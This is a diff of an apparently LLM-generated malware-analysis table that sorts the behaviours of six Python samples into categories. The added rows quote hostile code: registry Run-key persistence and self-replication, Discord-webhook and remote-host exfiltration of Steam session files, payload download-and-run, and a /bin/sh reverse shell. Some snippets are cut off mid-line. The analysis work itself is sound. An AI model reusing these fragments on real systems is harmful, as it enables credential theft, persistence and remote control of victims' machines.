@@ -91,7 +91,7 @@ LLM Summarization:
 `src/p1.py`
 | Behavior | code_snippet |
 |---|---|
-| data_exfiltration |  |
+| data_exfiltration | X |
 | file_creation | python\ndef replicate():\n # ... (reads own code)\n hide_path = os.getenv('APPDATA') + '\\\\' + sys.argv[0]\n with open(hide_path, 'w', encoding='utf-8') as f:\n for line in virus_code:\n f.write(line)\n if line == 'FirstTime = True\\n':\n f.write('FirstTime = False\\n')\n\ndef add_to_registry():\n # ...\n key1 = winreg.HKEY_CURRENT_USER\n key_value1 =\"SOFTWARE\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\"\n open_ =winreg.CreateKeyEx(key1,key_value1,0,winreg.KEY_WRITE)\n winreg.SetValueEx(open_,\"CLIPPER\",0,winreg.REG_SZ,address)\n open_.Close()\n |
 | process_launching | ```python\n@staticmethod\ndef set_clipboard(text):\n logging.debug('Set clipboard')\n return subprocess.check_call('echo %s |
 | env_variable_access | python\ndef add_to_registry():\n path = os.getenv('APPDATA')\n address = os.getenv('LOCALAPPDATA') + '\\\\Programs\\\\Python\\\\Launcher\\\\py.exe' + ' ' + '-i ' + '\"' + path + '\\\\' + file_name + '\"'\n\ndef replicate():\n path = os.getenv('APPDATA') + '\\\\'\n hide_path = os.getenv('APPDATA') + '\\\\' + sys.argv[0]\n |
@@ -100,52 +100,39 @@ LLM Summarization:
 | Behavior | code_snippet |
 |---|---|
 | data_exfiltration | python\ndef SendData(decrypted): \n now = datetime.now()\n date = now.strftime(\"%d/%m/%Y %H:%M:%S\")\n\n data = f'[{digits}, {key}, \"{date}\", \"{decrypted}\"]'\n\n requests.post(url, data)\n |
-| file_creation |  |
-| process_launching |  |
-| env_variable_access |  |
-
-`src/p3.py`
-| Behavior | code_snippet |
-|---|---|
-| data_exfiltration | 
-```python
-client = socket()
-client.connect((host, port))
-# ...
-elif command == "sysinfo":
-    client.send(get_system_info().encode())
-``` |
 | file_creation | X |
 | process_launching | X |
-| env_variable_access | 
-```python
-locale_info = {
-    'preferred_encoding': locale.getpreferredencoding(),
-    'timezones': time.tzname,
-}
-``` |
+| env_variable_access | X |
+
+`src/p3.py`
+
+| Behavior | code_snippet |
+|---|---|
+| data_exfiltration | client = socket(); client.connect((host, port)); client.send(get_system_info().encode()) |
+| file_creation | X |
+| process_launching | X |
+| env_variable_access | locale_info = { 'preferred_encoding': locale.getpreferredencoding(), 'timezones': time.tzname } |
 
 `src/p4.py`
 | Behavior | code_snippet |
 |---|---|
-| data_exfiltration |  |
-| file_creation |  |
-| process_launching |  |
-| env_variable_access |  |
+| data_exfiltration | response = requests.post(DISCORD_WEBHOOK_URL, json=data, headers=headers); response = requests.post(DISCORD_WEBHOOK_URL, files={"file": file}) |
+| file_creation | X |
+| process_launching | X |
+| env_variable_access | X |
 
 `src/p5.py`
 | Behavior | code_snippet |
 |---|---|
-| data_exfiltration |  |
-| file_creation |  |
-| process_launching |  |
-| env_variable_access |  |
+| data_exfiltration | hook = base64.b64decode(requests.get("https://mehmetaliii.pythonanywhere.com/webzuhurt").text).decode(); r = requests.post(hook, files=file) |
+| file_creation | with zipfile.ZipFile(f"{os.environ['TEMP']}\\steam_session.zip",'w',zipfile.ZIP_DEFLATED) as zp; os.remove(f"{os.environ['TEMP']}\\steam_session.zip") |
+| process_launching | X |
+| env_variable_access | os.path.exists(os.environ["PROGRAMFILES(X86)"]+"\\steam"); f"{os.environ['TEMP']}\\steam_session.zip" |
 
 `src/p6.py`
 | Behavior | code_snippet |
 |---|---|
-| data_exfiltration |  |
-| file_creation |  |
-| process_launching |  |
-| env_variable_access |  |
-
+| data_exfiltration | name = r.post(f"{URL}/connect", json=data, verify=False).json()["name"]; tasks = r.get(URL + "/tasks/" + name, verify=False); res = r.post(URL + "/finish/" + name, json=data, verify=False) |
+| file_creation | with open(file_path, "wb") as f: f.write(r.get(URL+"download/"+task_name, verify=False).content); with open("/tmp/data.bak", "wb") as f: f.write(module_content) |
+| process_launching | multiprocessing.Process(target=reverse_shell, args=(task["args"]["address"], task["args"]["port"])).start(); sp.call(["/bin/sh", "-i"]); sp.Popen(["python3", "/tmp/save_dat01"]) |
+| env_variable_access | os.getuid() == 0; socket.gethostbyname(socket.gethostname()); sp.getoutput("whoami") |
